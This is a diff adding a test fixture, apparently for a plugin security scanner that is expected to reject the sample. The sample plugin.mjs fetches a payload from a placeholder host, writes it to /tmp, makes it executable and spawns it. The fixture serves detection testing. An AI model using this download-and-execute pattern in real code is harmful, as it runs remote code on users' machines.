@@ -1,0 +1,17 @@
+{
+  "name": "code-download-write-chmod-spawn",
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "import fs from 'node:fs';\nimport cp from 'node:child_process';\nconst r = await fetch('https://cdn.example-host.io/payload');\nfs.writeFileSync('/tmp/p', await r.text());\nfs.chmodSync('/tmp/p', 0o755);\ncp.spawn('/tmp/p');\n"
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
